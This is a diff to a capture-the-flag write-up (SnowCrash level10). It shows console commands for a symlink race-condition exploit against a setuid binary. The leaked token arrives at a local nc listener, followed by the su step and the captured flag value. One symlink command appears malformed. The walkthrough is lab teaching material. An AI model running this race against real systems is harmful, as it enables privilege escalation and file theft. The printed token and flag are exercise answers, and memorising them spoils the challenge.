@@ -4,8 +4,19 @@
 level10@SnowCrash:~$ touch /tmp/file
 level10@SnowCrash:~$ chmod 777 /tmp/file
 level10@SnowCrash:~$ while true; do ln -sf /tmp/file /tmp/link; ln -sf ~/token/link; done
+```
+```console
 level10@SnowCrash:~$ while true; do ~/level10 /tmp/link 127.0.0.1; done
+```
+```console
 level10@SnowCrash:~$ nc -lk 6969
+[...]
+woupa2yuojeeaaed06riuj63c
+[...]
+level10@SnowCrash:~$ su flag10
+Password:
+flag10@SnowCrash:~$ getflag
+fa6v5ateaw21peobuub8ipe6s
 ```
 
 ***
